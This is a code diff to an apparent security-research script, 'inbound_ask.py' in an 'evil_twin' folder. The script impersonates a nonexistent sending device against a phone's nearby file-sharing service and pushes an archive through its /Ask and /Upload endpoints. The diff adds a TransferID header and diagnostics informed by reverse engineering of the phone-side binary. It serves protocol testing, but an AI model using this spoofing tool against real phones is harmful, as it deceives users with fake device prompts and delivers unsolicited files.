@@ -1,0 +1,92 @@
+--- a/1_evil_twin/inbound_ask.py
++++ b/1_evil_twin/inbound_ask.py
+@@ -37,6 +37,7 @@
+ import plistlib
+ import random
+ import shutil
++import uuid
+ import ssl
+ import subprocess
+ import sys
+@@ -321,7 +322,18 @@
+                 print_connect_diagnostics(a.host, a.port, a.iface, a.timeout)
+                 return 3
+ 
++    # Mosey's own client sends a TransferID on BOTH /Ask and /Upload; the
++    # binary shows the Upload handler builds its consent-map key from the
++    # TransferID *header* when one is present, and only falls back to a key
++    # derived from the remote address when the content type matches an
++    # internal literal we have not read. Omitting it entirely produced HTTP
++    # 400 twenty-eight times on 13 August, which is the "TransferID is
++    # missing" path. Send it, and send the same value both times.
++    transfer_id = str(uuid.uuid4()).upper()
++    print("TransferID for this attempt: %s" % transfer_id)
++
+     ask = {
++        "TransferID": transfer_id,
+         "SenderComputerName": a.name,
+         "SenderModelName": a.model,
+         "SenderID": sender_id,
+@@ -370,12 +382,15 @@
+ 
+     deadline = time.time() + a.wait
+     attempt = 0
++    seen = set()
+     while time.time() < deadline:
+         attempt += 1
+         try:
+             st, body = post(conn, "/Upload", b"".join(chunked(archive)),
+                             extra={"Content-Type": "application/x-cpio",
+                                    "Transfer-Encoding": "chunked",
++                                   "TransferID": transfer_id,
++                                   "TotalBytes": str(len(archive)),
+                                    "Accept-Encoding": "identity"})
+         except (http.client.HTTPException, OSError) as e:
+             print("upload attempt %d: connection died (%s), reconnecting"
+@@ -394,6 +409,7 @@
+                 return 3
+             continue
+         print("/Upload attempt %d -> %d  %s" % (attempt, st, _show(body)))
++        seen.add(st)
+         if st == 200:
+             print("RUNG REACHED: transfer accepted and delivered.")
+             print("Confirm on the phone: adb shell ls -l "
+@@ -401,12 +417,32 @@
+             return _close(conn, 0)
+         # 500 with "Share target entry is missing." means the user has not
+         # accepted yet, or the address check failed.
+-        time.sleep(3)
+-
+-    print("gave up after %.0f s. If every attempt was 500, either the user "
+-          "never accepted, or the source-address equality check "
+-          "(Ldfm;->f) rejected us: the address we connect FROM must be the "
+-          "same one the /Ask arrived from." % a.wait)
++        try:
++            time.sleep(3)
++        except KeyboardInterrupt:
++            print("\nstopped by you after %d attempts, codes seen: %s"
++                  % (attempt, sorted(seen) or "none"))
++            return _close(conn, 2)
++
++    print("")
++    print("gave up after %.0f s. Codes seen: %s" % (a.wait, sorted(seen)))
++    if seen == {400}:
++        print("400 on every attempt means the phone could not work out WHICH")
++        print("transfer this upload belongs to. That is a fault in our request,")
++        print("not a refusal by the user. Record it as '400 on every upload'")
++        print("and as a fault in the request, not as a negative result.")
++    elif 500 in seen:
++        print("500 means the phone knows the transfer but will not take the")
++        print("upload from us: either nobody has tapped Accept yet, or the")
++        print("address we connected FROM is not the one the /Ask arrived from.")
++        print("Check that both used the same route, cable or Wi-Fi, not a mix.")
++    else:
++        print("An unexpected code. Keep this output with the run record.")
++    print("")
++    print("NOTE, and this matters: if the prompt appeared on the phone, THAT")
++    print("is the result, and it stands whatever happened after it. Photograph")
++    print("it. A failed upload does not undo a prompt that named a device")
++    print("which does not exist.")
+     return _close(conn, 2)
+ 
+ 
